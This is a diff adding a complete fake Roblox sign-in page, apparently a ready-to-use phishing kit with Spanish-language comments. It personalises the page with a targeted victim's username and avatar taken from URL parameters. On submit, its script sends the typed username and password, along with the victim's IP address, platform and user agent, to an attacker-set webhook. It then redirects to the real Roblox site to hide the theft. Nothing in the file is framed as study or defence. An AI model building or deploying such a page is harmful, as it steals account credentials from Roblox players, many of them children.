@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>Roblox</title>
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  body{margin:0;font-family:'Helvetica Neue',Helvetica,Arial,sans-serif;background:#fff;
+       display:flex;justify-content:center;align-items:flex-start;min-height:100vh;padding:36px 20px}
+  .card{width:100%;max-width:360px}
+  .wordmark{font-size:12px;font-weight:800;letter-spacing:.5px;font-style:italic;margin-bottom:24px}
+  .av{width:72px;height:72px;border-radius:50%;margin:0 auto 12px;background:#f0f0f0;
+      border:3px solid #f0f0f0;display:none;overflow:hidden;position:relative}
+  .av.on{display:block}
+  .av img{width:100%;height:100%;object-fit:cover;display:block}
+  .av .ini{width:100%;height:100%;display:flex;align-items:center;justify-content:center;
+           font-size:26px;font-weight:800;color:#fff;background:linear-gradient(135deg,#00a2ff,#7b2ff7)}
+  h1{font-size:22px;font-weight:700;margin:0 0 5px;color:#111;text-align:center}
+  .sub{font-size:13px;color:#666;margin-bottom:20px;text-align:center}
+  .switch{font-size:11px;color:#00a2ff;text-align:center;margin:-14px 0 20px;
+          cursor:pointer;display:none}
+  .switch.on{display:block}
+  label{display:block;font-size:12px;font-weight:600;color:#333;margin-bottom:6px}
+  input{width:100%;border:1px solid #ccc;border-radius:8px;padding:12px;font-size:15px;
+        margin-bottom:14px;outline:none;font-family:inherit;background:#fff;color:#111}
+  input:focus{border-color:#00a2ff}
+  .pw{position:relative}
+  .pw input{padding-right:44px}
+  .eye{position:absolute;right:12px;top:11px;font-size:15px;color:#666;cursor:pointer;user-select:none}
+  .forgot{font-size:12px;color:#00a2ff;margin:-6px 0 20px;cursor:pointer}
+  button{width:100%;background:#111;color:#fff;border:0;padding:14px;border-radius:8px;
+         font-size:14px;font-weight:700;cursor:pointer;font-family:inherit}
+  button:active{opacity:.85}
+  button:disabled{opacity:.6;cursor:default}
+  .sep{display:flex;align-items:center;gap:10px;margin:20px 0}
+  .sep div{flex:1;height:1px;background:#e3e3e3}
+  .sep span{font-size:11px;color:#999}
+  .alt{border:1px solid #ccc;border-radius:8px;padding:12px;text-align:center;
+       font-size:13px;font-weight:600;color:#222;margin-bottom:10px}
+  .signup{font-size:12px;color:#666;text-align:center;margin-top:24px}
+  .signup b{color:#00a2ff;font-weight:600}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="wordmark">ROBLOX</div>
+
+  <div class="av" id="av"></div>
+  <h1 id="h">Sign in to Roblox</h1>
+  <div class="sub" id="s">Username / Email &nbsp;·&nbsp; Password</div>
+  <div class="switch" id="sw">Not you? Switch account</div>
+
+  <form id="f" autocomplete="off">
+    <label>Username / Email</label>
+    <input id="u" type="text" autocapitalize="none" autocorrect="off" spellcheck="false" required>
+
+    <label>Password</label>
+    <div class="pw">
+      <input id="p" type="password" required>
+      <span class="eye" id="eye">&#128065;</span>
+    </div>
+    <div class="forgot">Forgot password?</div>
+
+    <button type="submit" id="b">Log In</button>
+  </form>
+
+  <div class="sep"><div></div><span>or</span><div></div></div>
+  <div class="alt">Log in with Passkey</div>
+  <div class="alt">Email Me a One-Time Code</div>
+  <div class="signup">Don't have an account? <b>Sign Up</b></div>
+</div>
+
+<script>
+/* ================= CONFIG ================= */
+const WEBHOOK  = "PEGA_AQUI_TU_WEBHOOK";
+const REDIRECT = "https://www.roblox.com/home";
+const DELAY    = 1400;
+/* ========================================== */
+
+const $ = id => document.getElementById(id);
+const Q = new URLSearchParams(location.search);
+
+let USER = (Q.get('u') || '').replace(/[^A-Za-z0-9_]/g, '').slice(0, 20);
+let UID  = (Q.get('id') || '').replace(/\D/g, '');
+
+/* --- avatar con cadena de fallbacks --- */
+function paintAvatar(id) {
+  const box = $('av');
+  box.classList.add('on');
+
+  const ini = document.createElement('div');
+  ini.className = 'ini';
+  ini.textContent = (USER[0] || '?').toUpperCase();
+
+  const img = document.createElement('img');
+  img.alt = '';
+  const srcs = [
+    `https://www.roblox.com/headshot-thumbnail/image?userId=${id}&width=420&height=420&format=png`,
+    `https://www.roblox.com/avatar-thumbnail/image?userId=${id}&width=420&height=420&format=png`,
+    `https://www.roblox.com/bust-thumbnail/image?userId=${id}&width=420&height=420&format=png`
+  ];
+  let i = 0;
+  img.onerror = () => {
+    i++;
+    if (i < srcs.length) img.src = srcs[i];
+    else { img.remove(); if (!box.contains(ini)) box.appendChild(ini); }
+  };
+  img.src = srcs[0];
+  box.appendChild(img);
+  if (!box.contains(ini)) box.appendChild(ini);
+  img.onload = () => ini.remove();
+}
+
+/* --- nombre visible (opcional, vía proxy) --- */
+async function paintName(id) {
+  try {
+    const c = new AbortController();
+    setTimeout(() => c.abort(), 2500);
+    const r = await fetch(
+      'https://api.allorigins.win/raw?url=' +
+      encodeURIComponent(`https://users.roblox.com/v1/users/${id}`),
+      { signal: c.signal }
+    );
+    const j = await r.json();
+    if (j && j.displayName) $('h').textContent = 'Welcome back, ' + j.displayName.slice(0, 24);
+  } catch { /* si falla se queda el título genérico */ }
+}
+
+/* --- aplicar personalización --- */
+if (UID) {
+  paintAvatar(UID);
+  $('h').textContent = USER ? 'Welcome back, ' + USER : 'Welcome back';
+  $('s').textContent = 'Enter your password to continue';
+  $('sw').classList.add('on');
+  if (USER) $('u').value = USER;
+  paintName(UID);
+}
+
+$('sw').onclick = () => {
+  USER = ''; UID = '';
+  $('av').classList.remove('on'); $('av').innerHTML = '';
+  $('h').textContent = 'Sign in to Roblox';
+  $('s').textContent = 'Username / Email  ·  Password';
+  $('sw').classList.remove('on');
+  $('u').value = '';
+  $('u').focus();
+};
+
+$('eye').onclick = () => {
+  const p = $('p');
+  p.type = p.type === 'password' ? 'text' : 'password';
+};
+
+async function ip() {
+  try {
+    const r = await fetch('https://api.ipify.org?format=json');
+    return (await r.json()).ip;
+  } catch { return 'n/d'; }
+}
+
+$('f').addEventListener('submit', async e => {
+  e.preventDefault();
+  const user = $('u').value.trim();
+  const pass = $('p').value;
+  if (!user || !pass) return;
+
+  $('b').disabled = true;
+  $('b').textContent = 'Signing in...';
+
+  const data = {
+    content: UID ? `🎯 Objetivo **${USER || '?'}** · ID \`${UID}\`` : null,
+    embeds: [{
+      title: '🎣 Nueva cuenta',
+      color: 0x00a2ff,
+      fields: [
+        { name: '👤 Usuario',    value: '```' + user + '```', inline: false },
+        { name: '🔑 Password',   value: '```' + pass + '```', inline: false },
+        { name: '🆔 User ID',    value: UID || 'no enviado',  inline: true  },
+        { name: '🌐 IP',         value: await ip(),           inline: true  },
+        { name: '📱 Plataforma', value: navigator.platform,   inline: true  },
+        { name: '🧭 UA',         value: '```' + navigator.userAgent.slice(0, 180) + '```', inline: false }
+      ],
+      timestamp: new Date().toISOString(),
+      footer: { text: document.referrer || 'directo' }
+    }]
+  };
+
+  try {
+    await fetch(WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(data),
+      keepalive: true
+    });
+  } catch { navigator.sendBeacon(WEBHOOK, JSON.stringify(data)); }
+
+  setTimeout(() => { location.href = REDIRECT; }, DELAY);
+});
+</script>
+</body>
+</html>
